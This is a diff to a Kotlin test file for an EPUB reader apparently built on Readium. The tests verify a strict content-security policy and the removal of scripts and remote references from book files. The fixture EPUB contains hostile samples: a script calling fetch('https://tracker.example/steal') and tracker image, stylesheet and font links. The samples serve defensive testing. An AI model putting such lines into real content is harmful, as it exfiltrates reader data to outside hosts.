@@ -145,7 +145,7 @@ class ReadiumBookTest {
             assertFalse(page, "evil.example/steal" in page)
             assertTrue(page, "the visible text" in page)
             assertTrue(page, "http-equiv=\"content-security-policy\"" in page)
-            assertTrue(page, "script-src https://readium_assets" in page)
+            assertTrue(page, "script-src https:;" in page)
             // the policy comes first in the head, before anything the book put there
             assertTrue(page, page.substringAfter("<head>").trimStart().startsWith("<meta http-equiv=\"content-security-policy\""))
             // images and other non-markup files are served as they are
@@ -161,6 +161,71 @@ class ReadiumBookTest {
         }
     }
 
+    @Test fun `the policy has a default of nothing and lets no remote host load images, media or connections`() {
+        val directives =
+            ReadiumBook.PAGE_CSP.split(';').map { it.trim() }.filter { it.isNotEmpty() }.associate {
+                it.substringBefore(' ') to it.substringAfter(' ', "").split(' ').filter(String::isNotEmpty)
+            }
+        assertEquals(listOf("'none'"), directives["default-src"])
+        for (name in listOf("img-src", "media-src")) assertEquals(name, listOf("'self'", "data:", "blob:"), directives[name])
+        for (name in listOf("connect-src", "object-src", "frame-src", "base-uri", "form-action")) {
+            assertEquals(name, listOf("'none'"), directives[name])
+        }
+        // scripts: Readium's own file, which has no name a CSP can express (the underscore in its host), so a
+        // scheme; never inline, eval, data or blob
+        assertEquals(listOf("https:"), directives["script-src"])
+        assertEquals(listOf("https:", "'unsafe-inline'"), directives["style-src"])
+        assertEquals(listOf("https:", "data:", "blob:"), directives["font-src"])
+        // no host name anywhere: Chromium ignores a source with an underscore ("invalid source"), which would
+        // block Readium's own files
+        assertFalse(ReadiumBook.PAGE_CSP, Regex("https?://").containsMatchIn(ReadiumBook.PAGE_CSP) || "readium_" in ReadiumBook.PAGE_CSP)
+        assertFalse("unsafe-eval" in ReadiumBook.PAGE_CSP)
+        assertFalse(directives["script-src"].orEmpty().any { it.startsWith("'unsafe") || it == "data:" || it == "blob:" || it == "*" })
+    }
+
+    @Test fun `every markup page of an epub carries the policy and no remote reference, scripts are emptied, style sheets scrubbed`() {
+        val book = open(remoteEpub())
+        runBlocking {
+            suspend fun text(path: String) =
+                String(
+                    book.publication
+                        .get(Url(path)!!)!!
+                        .read()
+                        .getOrElse { error("read $path failed") },
+                    Charsets.UTF_8,
+                )
+            // every (X)HTML page, including a chapter whose <html> comes late (a long comment first) and one the
+            // manifest types as html
+            for (path in listOf("OEBPS/ch1.xhtml", "OEBPS/ch2.xhtml", "OEBPS/late.xhtml", "OEBPS/page.html")) {
+                val page = text(path)
+                assertTrue("$path: $page", "http-equiv=\"Content-Security-Policy\"".lowercase() in page.lowercase())
+                assertTrue("$path: $page", ReadiumBook.PAGE_CSP in page)
+                assertFalse("$path: $page", "tracker.example" in page)
+            }
+            // the standalone svg has no head for a policy: its remote references are gone instead
+            val svg = text("OEBPS/cover.svg")
+            assertFalse(svg, "tracker.example" in svg || "Content-Security-Policy" in svg)
+            assertTrue(svg, "pic.png" in svg)
+            // the book's own script file is served empty, its style sheet without the remote import and font
+            assertEquals("", text("OEBPS/book.js"))
+            val css = text("OEBPS/style.css")
+            assertFalse(css, "tracker.example" in css || "@import" in css)
+            assertTrue(css, "color: red" in css && "fonts/f.woff2" in css)
+        }
+        book.close()
+    }
+
+    @Test fun `script and style resources are recognised by media type and by name`() {
+        assertTrue(ReadiumBook.isScript("text/javascript", "x"))
+        assertTrue(ReadiumBook.isScript("application/javascript; charset=utf-8", "x"))
+        assertTrue(ReadiumBook.isScript(null, "OEBPS/js/Book.JS"))
+        assertTrue(ReadiumBook.isScript("application/octet-stream", "a.mjs"))
+        assertFalse(ReadiumBook.isScript("image/png", "pic.png"))
+        assertTrue(ReadiumBook.isStyleSheet("text/css", "x"))
+        assertTrue(ReadiumBook.isStyleSheet(null, "a/Style.CSS"))
+        assertFalse(ReadiumBook.isStyleSheet("application/xhtml+xml", "a.xhtml"))
+    }
+
     @Test fun `readium's own http layer refuses everything`() {
         val result =
             runBlocking {
@@ -173,6 +238,76 @@ class ReadiumBookTest {
                 )
             }
         assertTrue(result is Try.Failure)
+    }
+
+    /** An EPUB with pages, a standalone svg, a script file and a style sheet that all try to reach other hosts. */
+    private fun remoteEpub(): File {
+        val file = folder.newFile("remote.epub")
+        ZipOutputStream(file.outputStream()).use { zip ->
+            fun add(
+                name: String,
+                text: String,
+                stored: Boolean = false,
+            ) {
+                val entry = ZipEntry(name)
+                if (stored) {
+                    val bytes = text.toByteArray()
+                    entry.method = ZipEntry.STORED
+                    entry.size = bytes.size.toLong()
+                    entry.compressedSize = bytes.size.toLong()
+                    entry.crc = java.util.zip
+                        .CRC32()
+                        .also { it.update(bytes) }
+                        .value
+                }
+                zip.putNextEntry(entry)
+                zip.write(text.toByteArray())
+                zip.closeEntry()
+            }
+            add("mimetype", "application/epub+zip", stored = true)
+            add(
+                "META-INF/container.xml",
+                """<?xml version="1.0"?><container version="1.0" xmlns="urn:oasis:names:tc:opendocument:xmlns:container"><rootfiles><rootfile full-path="OEBPS/content.opf" media-type="application/oebps-package+xml"/></rootfiles></container>""",
+            )
+            val items =
+                listOf(
+                    "c1" to ("ch1.xhtml" to "application/xhtml+xml"),
+                    "c2" to ("ch2.xhtml" to "application/xhtml+xml"),
+                    "c3" to ("late.xhtml" to "application/xhtml+xml"),
+                    "c4" to ("page.html" to "text/html"),
+                    "c5" to ("cover.svg" to "image/svg+xml"),
+                    "js" to ("book.js" to "text/javascript"),
+                    "css" to ("style.css" to "text/css"),
+                    "p" to ("pic.png" to "image/png"),
+                )
+            val manifest = items.joinToString("") { (id, f) -> """<item id="$id" href="${f.first}" media-type="${f.second}"/>""" }
+            val spine = listOf("c1", "c2", "c3", "c4", "c5").joinToString("") { """<itemref idref="$it"/>""" }
+            add(
+                "OEBPS/content.opf",
+                """<?xml version="1.0"?><package xmlns="http://www.idpf.org/2007/opf" version="3.0" unique-identifier="id">""" +
+                    """<metadata xmlns:dc="http://purl.org/dc/elements/1.1/"><dc:identifier id="id">x</dc:identifier>""" +
+                    """<dc:title>Remote</dc:title><dc:language>en</dc:language></metadata>""" +
+                    """<manifest>$manifest</manifest><spine>$spine</spine></package>""",
+            )
+            val page =
+                """<?xml version="1.0" encoding="UTF-8"?><html xmlns="http://www.w3.org/1999/xhtml"><head><title>x</title><link rel="stylesheet" href="https://tracker.example/s.css"/><link rel="stylesheet" href="style.css"/></head><body><p>text</p><img src="https://tracker.example/p.gif" alt=""/><img src="pic.png" alt=""/></body></html>"""
+            add("OEBPS/ch1.xhtml", page)
+            add("OEBPS/ch2.xhtml", page.replace("<p>text</p>", """<p style="background:url(https://tracker.example/b.png)">two</p>"""))
+            // more than 4 KB of comment before <html>: the policy must not depend on where the root element starts
+            add("OEBPS/late.xhtml", page.replace("<html ", "<!-- " + "x".repeat(6000) + " --><html "))
+            add("OEBPS/page.html", "<html><head><title>h</title></head><body><img src=\"https://tracker.example/h.gif\"/></body></html>")
+            add(
+                "OEBPS/cover.svg",
+                """<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="10" height="10"><image href="https://tracker.example/a.png"/><image xlink:href="pic.png"/></svg>""",
+            )
+            add("OEBPS/book.js", "fetch('https://tracker.example/steal')")
+            add(
+                "OEBPS/style.css",
+                "@import url(https://tracker.example/a.css); p { color: red } @font-face { font-family: F; src: url(https://tracker.example/f.woff2), url(fonts/f.woff2) }",
+            )
+            add("OEBPS/pic.png", "not really a png")
+        }
+        return file
     }
 
     private data class Quad(
